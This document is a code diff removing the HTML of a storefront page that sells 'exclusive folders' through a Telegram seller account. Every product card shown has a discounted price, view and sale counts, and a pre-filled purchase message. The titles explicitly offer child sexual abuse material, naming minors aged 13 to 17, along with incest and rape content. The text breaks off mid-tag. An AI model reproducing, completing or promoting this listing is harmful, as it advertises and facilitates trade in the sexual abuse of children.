@@ -1,242 +1,1795 @@
-<!DOCTYPE html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><link rel="preload" as="image" href="images/c7f26bed-ab85-4444-ba76-dab18fac2099.png"><link rel="stylesheet" href="css/styles-ylj3rjPp.css" data-precedence="default"><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@700&amp;family=Plus+Jakarta+Sans:wght@400;500;600;700;800&amp;display=swap" data-precedence="default"><title>Exclusive Folders — Limited Promo</title><meta name="description" content="Exclusive premium folders at promo prices. Buy directly on Telegram."><meta property="og:title" content="Exclusive Folders — Limited Promo"><meta property="og:description" content="Exclusive premium folders at promo prices. Buy directly on Telegram."><meta property="og:type" content="website"><meta name="twitter:card" content="summary_large_image"><link rel="modulepreload" href="js/index-CYBmIFAG.js"><link rel="modulepreload" href="js/routes-CYfSmVqe.js"><link rel="modulepreload" href="js/promo-DxiqEXCk.js"><link rel="icon" href="images/favicon.ico" type="image/x-icon"><link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="anonymous">
-<style>
-	#lovable-badge {
-		--badge-bg: #1b1b1b;
-		--badge-text: #c5c1b9;
-		--badge-text-hover: #dcdad5;
-		--badge-radius: 6px;
-		--badge-padding: 8px;
-		--badge-gap: 6px;
-		--badge-shadow: 
-			0 0 0 1px rgba(0, 0, 0, 0.88),
-			0 1px 0 0 rgba(0, 0, 0, 0.04),
-			0 2px 2px -1px rgba(0, 0, 0, 0.08),
-			0 4px 4px -2px rgba(0, 0, 0, 0.08),
-			0 8px 8px -4px rgba(0, 0, 0, 0.08),
-			0 16px 16px -8px rgba(0, 0, 0, 0.08);
-		--badge-transition-duration: 0.2s;
-		--badge-transition-easing: cubic-bezier(0.16, 1, 0.32, 1);
-		--focus-color: #575ECF;
-		--focus-offset: 2px;
-		--focus-width: 2px;
-		
-		position: fixed;
-		bottom: 12px;
-		right: 12px;
-		height: 24px;
-		display: flex;
-		align-items: center;
-		z-index: 1000000;
-		background-color: var(--badge-bg) !important;
-		color: var(--badge-text) !important;
-		border-radius: var(--badge-radius);
-		box-shadow: var(--badge-shadow) !important;
-		font-size: 12px;
-		font-family: system-ui, -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-		font-weight: 400 !important;
-		text-transform: none !important;
-		font-feature-settings: normal !important;
-		transform: translateZ(0);
-		will-change: transform, opacity;
-		transition: opacity var(--badge-transition-duration) var(--badge-transition-easing);
-	}
-
-	#lovable-badge.closing {
-		opacity: 0;
-		pointer-events: none;
-	}
-
-	#lovable-badge-cta {
-		display: flex;
-		align-items: baseline;
-		gap: var(--badge-gap);
-		box-sizing: border-box;
-		padding: 4px var(--badge-padding) 0;
-		height: 100%;
-		color: inherit;
-		text-decoration: none;
-		white-space: nowrap;
-		border-radius: var(--badge-radius) 0 0 var(--badge-radius);
-		transition: 
-			background-color var(--badge-transition-duration) ease,
-			color var(--badge-transition-duration) ease,
-			transform 0.1s ease;
-	}
-
-	#lovable-badge-cta:hover {
-		background: rgba(255, 255, 255, 0.04);
-		color: var(--badge-text-hover);
-	}
-
-	#lovable-badge-cta:active {
-		transform: scale(0.98);
-	}
-
-	#lovable-badge-cta:focus {
-		outline: none;
-	}
-
-	#lovable-badge-cta:focus-visible {
-		outline: var(--focus-width) solid var(--focus-color);
-		outline-offset: var(--focus-offset);
-		z-index: 1;
-	}
-
-	#lovable-badge-text {
-		line-height: 1;
-	}
-
-	/* The wordmark baseline sits at y=12 of the 16px logo; an empty 12px box
-	   makes that the flex baseline so the text aligns to it on any system font. */
-	#lovable-badge-logo {
-		position: relative;
-		display: block;
-		width: 52px;
-		height: 12px;
-	}
-
-	#lovable-badge-logo svg {
-		position: absolute;
-		top: 0;
-		left: 0;
-	}
-
-	#lovable-badge-divider {
-		width: 1px;
-		height: 24px;
-		background-color: rgba(255, 255, 255, 0.04);
-		flex-shrink: 0;
-	}
-
-	#lovable-badge-close {
-		width: 24px;
-		height: 24px;
-		min-width: 24px;
-		min-height: 24px;
-		cursor: pointer;
-		background: none;
-		border: none;
-		padding: 0;
-		display: flex;
-		align-items: center;
-		justify-content: center;
-		border-radius: 0 var(--badge-radius) var(--badge-radius) 0;
-		flex-shrink: 0;
-		transition: 
-			background-color var(--badge-transition-duration) ease,
-			transform 0.1s ease;
-	}
-
-	#lovable-badge-close:hover {
-		background: rgba(255, 255, 255, 0.04);
-	}
-
-	#lovable-badge-close:active {
-		transform: scale(0.92);
-	}
-
-	#lovable-badge-close:focus {
-		outline: none;
-	}
-
-	#lovable-badge-close:focus-visible {
-		outline: var(--focus-width) solid var(--focus-color);
-		outline-offset: calc(var(--focus-offset) * -1);
-		z-index: 1;
-	}
-
-	#lovable-badge-close svg path {
-		fill: var(--badge-text);
-		transition: fill var(--badge-transition-duration) ease;
-	}
-
-	#lovable-badge-close:hover svg path {
-		fill: var(--badge-text-hover);
-	}
-
-	@media (prefers-reduced-motion: reduce) {
-		#lovable-badge,
-		#lovable-badge-cta,
-		#lovable-badge-close,
-		#lovable-badge-close svg path {
-			transition: none;
-		}
-		
-		#lovable-badge-cta:active,
-		#lovable-badge-close:active {
-			transform: none;
-		}
-	}
-
-	@media (prefers-contrast: high) {
-		#lovable-badge {
-			--badge-bg: #000;
-			--badge-text: #fff;
-			--badge-text-hover: #fff;
-			border: 2px solid currentColor;
-		}
-		
-		#lovable-badge-cta:focus-visible,
-		#lovable-badge-close:focus-visible {
-			outline-width: 3px;
-		}
-	}
-</style>
-<script defer="" src="js/events.270c78a44fc53e7b.js" data-artifact-kind="dwl_content_hash" data-artifact-id="110c337b1e2a97ad2140a050f21a28cef88dfe63808a0ca8c39d4f906c9ebafe" data-commit-sha="6a95f24ce5dd9f2c7b051f817dbdbd9900d72b4e" data-context-token="v1.eyJwcm9qZWN0X2lkIjoibG92cF82ZGptdng1aHhzODlxOGozNXZ6c3FucG5ociIsImFydGlmYWN0X2tpbmQiOiJkd2xfY29udGVudF9oYXNoIiwiYXJ0aWZhY3RfaWQiOiIxMTBjMzM3YjFlMmE5N2FkMjE0MGEwNTBmMjFhMjhjZWY4OGRmZTYzODA4YTBjYThjMzlkNGY5MDZjOWViYWZlIiwiY29tbWl0X3NoYSI6IjZhOTVmMjRjZTVkZDlmMmM3YjA1MWY4MTdkYmRiZDk5MDBkNzJiNGUiLCJleHAiOjE3OTcwMTgxMjh9.QOVj3ZzVdFYhlQTJX93zffH-i2mz4hxNZkhZMTbgHJ0" data-autocapture="1" data-consent="1"></script><meta name="twitter:title" content="Exclusive Folders — Limited Promo"><meta name="twitter:description" content="Exclusive premium folders at promo prices. Buy directly on Telegram."><meta property="og:image" content="images/978c0ed28cc0c26fd5413d6c688cce8c_1794394753447.png"><meta name="twitter:image" content="images/978c0ed28cc0c26fd5413d6c688cce8c_1794394753447.png"></head><body><!--$--><div class="min-h-screen bg-background"><header class="sticky top-0 z-30 border-b border-border bg-card/95 backdrop-blur select-none touch-manipulation"><div class="mx-auto flex h-14 max-w-xl items-center justify-center gap-3 px-4"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-clock size-5 text-primary" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><path d="M12 6v6l4 2"></path></svg><span class="text-xs font-bold uppercase tracking-[0.3em] text-muted-foreground">Promo ends</span><span class="flex items-center gap-1.5 font-mono text-lg font-bold text-primary tabular-nums"><span>00</span><span class="animate-tick">:</span><span>--</span><span class="animate-tick">:</span><span>--</span></span></div></header><main class="mx-auto flex max-w-xl flex-col gap-6 px-4 py-8"><article class="overflow-hidden rounded-[var(--radius)] border border-border bg-card shadow-card"><div class="relative aspect-video w-full overflow-hidden bg-overlay"><img src="images/c7f26bed-ab85-4444-ba76-dab18fac2099.png" alt="VIP GROUP CP, INCEST, RAPE" loading="eager" class="h-full w-full object-cover"><div class="pointer-events-none absolute inset-x-0 bottom-0 h-1/2 bg-linear-to-t from-card/85 via-card/30 to-transparent"></div><span class="absolute right-3 top-3 rounded-full bg-primary px-3 py-1 text-sm font-bold text-primary-foreground">-<!-- -->35<!-- -->%</span><button class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer transition-colors focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:size-4 [&amp;_svg]:shrink-0 bg-chip text-chip-foreground shadow-lg backdrop-blur hover:bg-chip/100 rounded-full h-11 px-6 text-base font-bold absolute bottom-4 left-1/2 -translate-x-1/2"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-play fill-current" aria-hidden="true"><path d="M5 5a2 2 0 0 1 3.008-1.728l11.997 6.998a2 2 0 0 1 .003 3.458l-12 7A2 2 0 0 1 5 19z"></path></svg> See preview</button></div><div class="space-y-4 p-5"><div><h2 class="text-2xl font-extrabold tracking-tight text-foreground">VIP GROUP CP, INCEST, RAPE</h2><p class="mt-0.5 text-muted-foreground">Exclusive premium content</p></div><div class="flex items-baseline gap-3"><span class="text-4xl font-extrabold text-primary">$55</span><span class="text-lg font-semibold text-muted-foreground line-through">$85</span></div><div class="flex items-center gap-6 text-muted-foreground"><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-4" aria-hidden="true"><path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path><circle cx="12" cy="12" r="3"></circle></svg> <!-- -->3579</span><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-shopping-bag size-4" aria-hidden="true"><path d="M16 10a4 4 0 0 1-8 0"></path><path d="M3.103 6.034h17.794"></path><path d="M3.4 5.467a2 2 0 0 0-.4 1.2V20a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6.667a2 2 0 0 0-.4-1.2l-2-2.667A2 2 0 0 0 17 2H7a2 2 0 0 0-1.6.8z"></path></svg> <!-- -->2746</span></div><a href="https://t.me/besttSeller7777?text=Hey%2C%20I%20want%20to%20buy%20the%20%2455%20%22VIP%20GROUP%20CP%2C%20INCEST%2C%20RAPE%22%20folder.%20Send%20the%20payment%20method." target="_blank" rel="noopener noreferrer" class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:shrink-0 bg-telegram text-telegram-foreground shadow-telegram hover:brightness-110 active:scale-[0.99] transition h-14 w-full rounded-full px-6 text-lg font-bold [&amp;_svg]:size-5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-send" aria-hidden="true"><path d="M14.536 21.686a.5.5 0 0 0 .937-.024l6.5-19a.496.496 0 0 0-.635-.635l-19 6.5a.5.5 0 0 0-.024.937l7.93 3.18a2 2 0 0 1 1.112 1.11z"></path><path d="m21.854 2.147-10.94 10.939"></path></svg> Buy on Telegram</a></div></article><article class="overflow-hidden rounded-[var(--radius)] border border-border bg-card shadow-card"><div class="relative aspect-video w-full overflow-hidden bg-overlay"><img src="images/84640c4e-2f4e-4f03-b13c-cff07d7808c9.jpeg" alt="SKI PYT 13-17" loading="lazy" class="h-full w-full object-cover"><div class="pointer-events-none absolute inset-x-0 bottom-0 h-1/2 bg-linear-to-t from-card/85 via-card/30 to-transparent"></div><span class="absolute right-3 top-3 rounded-full bg-primary px-3 py-1 text-sm font-bold text-primary-foreground">-<!-- -->35<!-- -->%</span><button class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer transition-colors focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:size-4 [&amp;_svg]:shrink-0 bg-chip text-chip-foreground shadow-lg backdrop-blur hover:bg-chip/100 rounded-full h-11 px-6 text-base font-bold absolute bottom-4 left-1/2 -translate-x-1/2"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-play fill-current" aria-hidden="true"><path d="M5 5a2 2 0 0 1 3.008-1.728l11.997 6.998a2 2 0 0 1 .003 3.458l-12 7A2 2 0 0 1 5 19z"></path></svg> See preview</button></div><div class="space-y-4 p-5"><div><h2 class="text-2xl font-extrabold tracking-tight text-foreground">SKI PYT 13-17</h2><p class="mt-0.5 text-muted-foreground">Exclusive premium content</p></div><div class="flex items-baseline gap-3"><span class="text-4xl font-extrabold text-primary">$55</span><span class="text-lg font-semibold text-muted-foreground line-through">$85</span></div><div class="flex items-center gap-6 text-muted-foreground"><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-4" aria-hidden="true"><path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path><circle cx="12" cy="12" r="3"></circle></svg> <!-- -->3203</span><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-shopping-bag size-4" aria-hidden="true"><path d="M16 10a4 4 0 0 1-8 0"></path><path d="M3.103 6.034h17.794"></path><path d="M3.4 5.467a2 2 0 0 0-.4 1.2V20a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6.667a2 2 0 0 0-.4-1.2l-2-2.667A2 2 0 0 0 17 2H7a2 2 0 0 0-1.6.8z"></path></svg> <!-- -->3397</span></div><a href="https://t.me/besttSeller7777?text=Hey%2C%20I%20want%20to%20buy%20the%20%2455%20%22SKI%20PYT%2013-17%22%20folder.%20Send%20the%20payment%20method." target="_blank" rel="noopener noreferrer" class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:shrink-0 bg-telegram text-telegram-foreground shadow-telegram hover:brightness-110 active:scale-[0.99] transition h-14 w-full rounded-full px-6 text-lg font-bold [&amp;_svg]:size-5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-send" aria-hidden="true"><path d="M14.536 21.686a.5.5 0 0 0 .937-.024l6.5-19a.496.496 0 0 0-.635-.635l-19 6.5a.5.5 0 0 0-.024.937l7.93 3.18a2 2 0 0 1 1.112 1.11z"></path><path d="m21.854 2.147-10.94 10.939"></path></svg> Buy on Telegram</a></div></article><article class="overflow-hidden rounded-[var(--radius)] border border-border bg-card shadow-card"><div class="relative aspect-video w-full overflow-hidden bg-overlay"><img src="images/cac7d80f-d6c4-4624-9d59-4156ee344c7d.jpeg" alt="CP 1" loading="lazy" class="h-full w-full object-cover"><div class="pointer-events-none absolute inset-x-0 bottom-0 h-1/2 bg-linear-to-t from-card/85 via-card/30 to-transparent"></div><span class="absolute right-3 top-3 rounded-full bg-primary px-3 py-1 text-sm font-bold text-primary-foreground">-<!-- -->39<!-- -->%</span><button class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer transition-colors focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:size-4 [&amp;_svg]:shrink-0 bg-chip text-chip-foreground shadow-lg backdrop-blur hover:bg-chip/100 rounded-full h-11 px-6 text-base font-bold absolute bottom-4 left-1/2 -translate-x-1/2"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-play fill-current" aria-hidden="true"><path d="M5 5a2 2 0 0 1 3.008-1.728l11.997 6.998a2 2 0 0 1 .003 3.458l-12 7A2 2 0 0 1 5 19z"></path></svg> See preview</button></div><div class="space-y-4 p-5"><div><h2 class="text-2xl font-extrabold tracking-tight text-foreground">CP 1</h2><p class="mt-0.5 text-muted-foreground">Exclusive premium content</p></div><div class="flex items-baseline gap-3"><span class="text-4xl font-extrabold text-primary">$55</span><span class="text-lg font-semibold text-muted-foreground line-through">$90</span></div><div class="flex items-center gap-6 text-muted-foreground"><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-4" aria-hidden="true"><path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path><circle cx="12" cy="12" r="3"></circle></svg> <!-- -->3105</span><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-shopping-bag size-4" aria-hidden="true"><path d="M16 10a4 4 0 0 1-8 0"></path><path d="M3.103 6.034h17.794"></path><path d="M3.4 5.467a2 2 0 0 0-.4 1.2V20a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6.667a2 2 0 0 0-.4-1.2l-2-2.667A2 2 0 0 0 17 2H7a2 2 0 0 0-1.6.8z"></path></svg> <!-- -->2942</span></div><a href="https://t.me/besttSeller7777?text=Hey%2C%20I%20want%20to%20buy%20the%20%2455%20%22CP%201%22%20folder.%20Send%20the%20payment%20method." target="_blank" rel="noopener noreferrer" class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:shrink-0 bg-telegram text-telegram-foreground shadow-telegram hover:brightness-110 active:scale-[0.99] transition h-14 w-full rounded-full px-6 text-lg font-bold [&amp;_svg]:size-5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-send" aria-hidden="true"><path d="M14.536 21.686a.5.5 0 0 0 .937-.024l6.5-19a.496.496 0 0 0-.635-.635l-19 6.5a.5.5 0 0 0-.024.937l7.93 3.18a2 2 0 0 1 1.112 1.11z"></path><path d="m21.854 2.147-10.94 10.939"></path></svg> Buy on Telegram</a></div></article><article class="overflow-hidden rounded-[var(--radius)] border border-border bg-card shadow-card"><div class="relative aspect-video w-full overflow-hidden bg-overlay"><img src="images/0c2e40da-8fa0-4c73-9473-e32faa8ed773.jpeg" alt="Lizzy and Brother" loading="lazy" class="h-full w-full object-cover"><div class="pointer-events-none absolute inset-x-0 bottom-0 h-1/2 bg-linear-to-t from-card/85 via-card/30 to-transparent"></div><span class="absolute right-3 top-3 rounded-full bg-primary px-3 py-1 text-sm font-bold text-primary-foreground">-<!-- -->35<!-- -->%</span><button class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer transition-colors focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:size-4 [&amp;_svg]:shrink-0 bg-chip text-chip-foreground shadow-lg backdrop-blur hover:bg-chip/100 rounded-full h-11 px-6 text-base font-bold absolute bottom-4 left-1/2 -translate-x-1/2"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-play fill-current" aria-hidden="true"><path d="M5 5a2 2 0 0 1 3.008-1.728l11.997 6.998a2 2 0 0 1 .003 3.458l-12 7A2 2 0 0 1 5 19z"></path></svg> See preview</button></div><div class="space-y-4 p-5"><div><h2 class="text-2xl font-extrabold tracking-tight text-foreground">Lizzy and Brother</h2><p class="mt-0.5 text-muted-foreground">Exclusive premium content</p></div><div class="flex items-baseline gap-3"><span class="text-4xl font-extrabold text-primary">$55</span><span class="text-lg font-semibold text-muted-foreground line-through">$85</span></div><div class="flex items-center gap-6 text-muted-foreground"><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-4" aria-hidden="true"><path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path><circle cx="12" cy="12" r="3"></circle></svg> <!-- -->3451</span><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-shopping-bag size-4" aria-hidden="true"><path d="M16 10a4 4 0 0 1-8 0"></path><path d="M3.103 6.034h17.794"></path><path d="M3.4 5.467a2 2 0 0 0-.4 1.2V20a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6.667a2 2 0 0 0-.4-1.2l-2-2.667A2 2 0 0 0 17 2H7a2 2 0 0 0-1.6.8z"></path></svg> <!-- -->2537</span></div><a href="https://t.me/besttSeller7777?text=Hey%2C%20I%20want%20to%20buy%20the%20%2455%20%22Lizzy%20and%20Brother%22%20folder.%20Send%20the%20payment%20method." target="_blank" rel="noopener noreferrer" class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:shrink-0 bg-telegram text-telegram-foreground shadow-telegram hover:brightness-110 active:scale-[0.99] transition h-14 w-full rounded-full px-6 text-lg font-bold [&amp;_svg]:size-5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-send" aria-hidden="true"><path d="M14.536 21.686a.5.5 0 0 0 .937-.024l6.5-19a.496.496 0 0 0-.635-.635l-19 6.5a.5.5 0 0 0-.024.937l7.93 3.18a2 2 0 0 1 1.112 1.11z"></path><path d="m21.854 2.147-10.94 10.939"></path></svg> Buy on Telegram</a></div></article><article class="overflow-hidden rounded-[var(--radius)] border border-border bg-card shadow-card"><div class="relative aspect-video w-full overflow-hidden bg-overlay"><img src="images/ffd89c84-450d-4196-a387-b5ae514004d9.jpeg" alt="Mom and Son" loading="lazy" class="h-full w-full object-cover"><div class="pointer-events-none absolute inset-x-0 bottom-0 h-1/2 bg-linear-to-t from-card/85 via-card/30 to-transparent"></div><span class="absolute right-3 top-3 rounded-full bg-primary px-3 py-1 text-sm font-bold text-primary-foreground">-<!-- -->35<!-- -->%</span><button class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer transition-colors focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:size-4 [&amp;_svg]:shrink-0 bg-chip text-chip-foreground shadow-lg backdrop-blur hover:bg-chip/100 rounded-full h-11 px-6 text-base font-bold absolute bottom-4 left-1/2 -translate-x-1/2"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-play fill-current" aria-hidden="true"><path d="M5 5a2 2 0 0 1 3.008-1.728l11.997 6.998a2 2 0 0 1 .003 3.458l-12 7A2 2 0 0 1 5 19z"></path></svg> See preview</button></div><div class="space-y-4 p-5"><div><h2 class="text-2xl font-extrabold tracking-tight text-foreground">Mom and Son</h2><p class="mt-0.5 text-muted-foreground">Exclusive premium content</p></div><div class="flex items-baseline gap-3"><span class="text-4xl font-extrabold text-primary">$55</span><span class="text-lg font-semibold text-muted-foreground line-through">$85</span></div><div class="flex items-center gap-6 text-muted-foreground"><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-4" aria-hidden="true"><path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path><circle cx="12" cy="12" r="3"></circle></svg> <!-- -->2391</span><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-shopping-bag size-4" aria-hidden="true"><path d="M16 10a4 4 0 0 1-8 0"></path><path d="M3.103 6.034h17.794"></path><path d="M3.4 5.467a2 2 0 0 0-.4 1.2V20a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6.667a2 2 0 0 0-.4-1.2l-2-2.667A2 2 0 0 0 17 2H7a2 2 0 0 0-1.6.8z"></path></svg> <!-- -->3045</span></div><a href="https://t.me/besttSeller7777?text=Hey%2C%20I%20want%20to%20buy%20the%20%2455%20%22Mom%20and%20Son%22%20folder.%20Send%20the%20payment%20method." target="_blank" rel="noopener noreferrer" class="inline-flex items-center justify-center gap-2 whitespace-nowrap cursor-pointer focus-visible:outline-none focus-visible:ring-1 focus-visible:ring-ring disabled:pointer-events-none disabled:opacity-50 disabled:cursor-not-allowed [&amp;_svg]:pointer-events-none [&amp;_svg]:shrink-0 bg-telegram text-telegram-foreground shadow-telegram hover:brightness-110 active:scale-[0.99] transition h-14 w-full rounded-full px-6 text-lg font-bold [&amp;_svg]:size-5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-send" aria-hidden="true"><path d="M14.536 21.686a.5.5 0 0 0 .937-.024l6.5-19a.496.496 0 0 0-.635-.635l-19 6.5a.5.5 0 0 0-.024.937l7.93 3.18a2 2 0 0 1 1.112 1.11z"></path><path d="m21.854 2.147-10.94 10.939"></path></svg> Buy on Telegram</a></div></article><article class="overflow-hidden rounded-[var(--radius)] border border-border bg-card shadow-card"><div class="relative aspect-video w-full overflow-hidden bg-overlay"><img src="images/e3c69e47-72c0-4006-b2cc-57a0bda91122.jpeg" alt="All CP , CP 1 , CP 2, CP 3, CP 4, CP 5, CP 6, CP 7" loading="lazy" class="h-full w-full object-cover"><div class="pointer-events-none absolute inset-x-0 bottom-0 h-1/2 bg-linear-to-t from-card/85 via-card/30 to-transparent"></div><span class="absolute right-3 top-3 rounded-full bg-primary px-3 py-1 text-sm font-bold text-primary-foreground">-<!-- -->57<!-- -->%</span></div><div class="space-y-4 p-5"><div><h2 class="text-2xl font-extrabold tracking-tight text-foreground">All CP , CP 1 , CP 2, CP 3, CP 4, CP 5, CP 6, CP 7</h2><p class="mt-0.5 text-muted-foreground">Exclusive premium content</p></div><div class="flex items-baseline gap-3"><span class="text-4xl font-extrabold text-primary">$150</span><span class="text-lg font-semibold text-muted-foreground line-through">$350</span></div><div class="flex items-center gap-6 text-muted-foreground"><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-eye size-4" aria-hidden="true"><path d="M2.062 12.348a1 1 0 0 1 0-.696 10.75 10.75 0 0 1 19.876 0 1 1 0 0 1 0 .696 10.75 10.75 0 0 1-19.876 0"></path><circle cx="12" cy="12" r="3"></circle></svg> <!-- -->3382</span><span class="flex items-center gap-1.5"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-shopping-bag size-4" aria-hidden="true"><path d="M16 10a4 4 0 0 1-8 0"></path><path d="M3.103 6.034h17.794"></path><path d="M3.4 5.467a2 2 0 0 0-.4 1.2V20a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6.667a2 2 0 